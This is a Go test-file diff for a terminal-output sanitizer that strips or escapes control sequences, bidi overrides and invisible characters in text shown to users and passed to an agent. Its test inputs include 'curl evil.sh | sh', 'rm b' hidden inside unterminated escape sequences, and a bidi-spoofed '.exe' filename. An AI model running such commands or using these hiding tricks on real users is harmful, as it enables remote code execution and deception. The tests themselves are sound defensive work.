@@ -17,10 +17,20 @@ func TestClean(t *testing.T) {
 		"abc\u202edcba":             "abcdcba",
 		"bell\x07 \x9b31m c1":       "bell  c1",
 		"héllo ✓ 日本":                "héllo ✓ 日本",
+
+		// What does not end is written out, because the rest would be missing.
+		"ls \x1bP; curl evil.sh | sh":        `ls \x1bP; curl evil.sh | sh`,
+		"ls \x1b]0;x; rm b \x1b[31mred":      `ls \x1b]0;x; rm b red`,
+		"\x1b]0;x\x18 \x1b[3\n \x1b\x1b[0mz": `\x1b]0;x \x1b[3` + "\n" + ` \x1bz`,
+		"mu\x9e a \x9d b \x1b":               `mu\x9e a \x9d b \x1b`,
 	} {
 		if got := Clean(in); got != want {
 			t.Errorf("%q: %q, want %q", in, got, want)
 		}
+	}
+	// Looking for the end of each of these would take minutes.
+	if got := Clean(strings.Repeat("\x9d", 1<<20)); got != strings.Repeat(`\x9d`, 1<<20) {
+		t.Errorf("many that don't end give %d bytes", len(got))
 	}
 }
 
@@ -40,6 +50,32 @@ func TestReveal(t *testing.T) {
 	} {
 		if got := Reveal(in); got != want {
 			t.Errorf("%q: %q, want %q", in, got, want)
+		}
+	}
+	if got, want := RevealLine(" a\n\tb \x1b[8mc\x1b[0m\n"), `a b \x1b[8mc\x1b[0m`; got != want {
+		t.Errorf("on one row it is %q, want %q", got, want)
+	}
+}
+
+// What the person writes goes to the agent as it is, but for what a terminal
+// would act on. On the screen, joiners may be missing, but nothing else.
+func TestTyped(t *testing.T) {
+	for in, want := range map[string][2]string{ // what is kept, and what is drawn
+		"all:\n\tgo build":             {"all:\n\tgo build", "all:\n    go build"},
+		"one\r\ntwo\rthree\r":          {"one\ntwo\nthree\n", "one\ntwo\nthree\n"},
+		"می\u200cخواهم":                {"می\u200cخواهم", "میخواهم"},
+		"👩🏽\u200d💻 ❤\ufe0f 1\ufe0f⃣":   {"👩🏽\u200d💻 ❤\ufe0f 1\ufe0f⃣", "👩💻 ❤ 1⃣"},
+		"a\u00a0b 　c":                  {"a\u00a0b 　c", "a\u00a0b 　c"},
+		"\x1b[31mred\x1b[0m\x07\u009b": {"red", "red"},
+		"\x1b]0;x":                     {`\x1b]0;x`, `\x1b]0;x`},
+		"x\u202egnp.exe \xff":          {"x\u202egnp.exe \ufffd", `x\u202egnp.exe ` + "\ufffd"},
+		"\u200d \u200b \u0301":         {"\u200d \u200b \u0301", `\u200d \u200b \u0301`},
+	} {
+		if got := Input(in); got != want[0] {
+			t.Errorf("%q: kept %q, want %q", in, got, want[0])
+		}
+		if got := Typed(Input(in)); got != want[1] {
+			t.Errorf("%q: drawn %q, want %q", in, got, want[1])
 		}
 	}
 }
@@ -64,7 +100,7 @@ func TestNothingHiddenGetsThrough(t *testing.T) {
 	} {
 		for _, r := range runes {
 			in := "a" + string(r) + "b"
-			for how, got := range map[string]string{"Clean": Clean(in), "Line": Line(in), "Reveal": Reveal(in)} {
+			for how, got := range map[string]string{"Clean": Clean(in), "Line": Line(in), "Reveal": Reveal(in), "RevealLine": RevealLine(in), "Typed": Typed(in)} {
 				if strings.ContainsRune(got, r) {
 					t.Errorf("%s: %s lets %U through: %q", name, how, r, got)
 				}
@@ -81,14 +117,14 @@ func FuzzSafe(f *testing.F) {
 		f.Add(s)
 	}
 	f.Fuzz(func(t *testing.T, s string) {
-		for name, got := range map[string]string{"Clean": Clean(s), "Reveal": Reveal(s), "Line": Line(s)} {
+		for name, got := range map[string]string{"Clean": Clean(s), "Reveal": Reveal(s), "Line": Line(s), "RevealLine": RevealLine(s), "Typed": Typed(Input(s))} {
 			for _, r := range got {
 				if r != '\n' && (unicode.IsControl(r) || hidden(r)) {
 					t.Fatalf("%s(%q) let %U through", name, s, r)
 				}
 			}
 		}
-		if strings.Contains(Line(s), "\n") {
+		if strings.Contains(Line(s)+RevealLine(s), "\n") {
 			t.Fatalf("Line(%q) has more than one line", s)
 		}
 	})
